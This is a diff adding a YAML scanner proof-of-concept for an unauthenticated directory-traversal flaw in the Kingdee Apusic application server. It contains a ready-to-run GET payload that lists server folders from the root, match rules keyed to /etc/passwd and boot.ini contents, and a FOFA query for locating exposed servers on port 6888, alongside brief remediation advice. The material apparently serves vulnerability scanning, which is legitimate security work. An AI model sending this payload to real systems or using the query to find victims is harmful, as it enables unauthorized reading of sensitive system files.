@@ -1,0 +1,114 @@
+Id:
+VulnIde: 'vuln-Tss-6918'
+Name: 'J17-6金蝶-Apusic应用服务器-目录遍历'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/admin/protected/selector/server_file/folders?parent=/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/107.0.712.36 Safari/537.36
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】J17-6金蝶-Apusic应用服务器-目录遍历
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EJ17-6金蝶-Apusic应用服务器-目录遍历%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3E由于金蝶Apusic应用服务器 /admin/protected/selector/server_file/files、/admin/protected/selector/server_file/folders 等接口没有进行校验和过滤，直接将参数拼接到文件操作中，导致出现目录遍历漏洞，未经身份验证的远程攻击者可通过此漏洞读取系统内部系统文件路径及信息，导致信息泄露，系统处于极不安全状态。%3C/p%3E
+  %3Ch3%3E影响版本：%3C/h3%3E
+  %3Cp%3EApusic_port = 6888%3C!-- raw HTML omitted --%3EApusic_version = 9.0、9.1%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725971433392462.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3E(body="easSessionId" || header="easportal" || header="eassso/login" || banner="eassso/login" || body="/eassso/common" || (title="EAS系统登录" && body="金蝶") || header="EASSESSIONID" || banner="EASSESSIONID") && port="6888"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /admin/protected/selector/server_file/files?folder=/ HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/107.0.712.36 Safari/537.36
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  %3C/pre%3E
+  %3Cp%3E效果图:%3C!-- raw HTML omitted --%3E%3Cimg src
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-17117）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=117117
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725971433392462.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725971433139485.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725971433863314.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: J17-6金蝶-Apusic应用服务器-目录遍历
+    Description: |
+      【语料描述】J17-6金蝶-Apusic应用服务器-目录遍历
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EJ17-6金蝶-Apusic应用服务器-目录遍历%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3E由于金蝶Apusic应用服务器 /admin/protected/selector/server_file/files、/admin/protected/selector/server_file/folders 等接口没有进行校验和过滤，直接将参数拼接到文件操作中，导致出现目录遍历漏洞，未经身份验证的远程攻击者可通过此漏洞读取系统内部系统文件路径及信息，导致信息泄露，系统处于极不安全状态。%3C/p%3E
+      %3Ch3%3E影响版本：%3C/h3%3E
+      %3Cp%3EApusic_port = 6888%3C!-- raw HTML omitted --%3EApusic_version = 9.0、9.1%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725971433392462.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3E(body="easSessionId" || header="easportal" || header="eassso/login" || banner="eassso/login" || body="/eassso/common" || (title="EAS系统登录" && body="金蝶") || header="EASSESSIONID" || banner="EASSESSIONID") && port="6888"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /admin/protected/selector/server_file/files?folder=/ HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/107.0.712.36 Safari/537.36
+      Accept-Encoding: gzip, deflate
+      Connection: close
+      %3C/pre%3E
+      %3Cp%3E效果图:%3C!-- raw HTML omitted --%3E%3Cimg src
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-17117）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-17117)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-17117). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
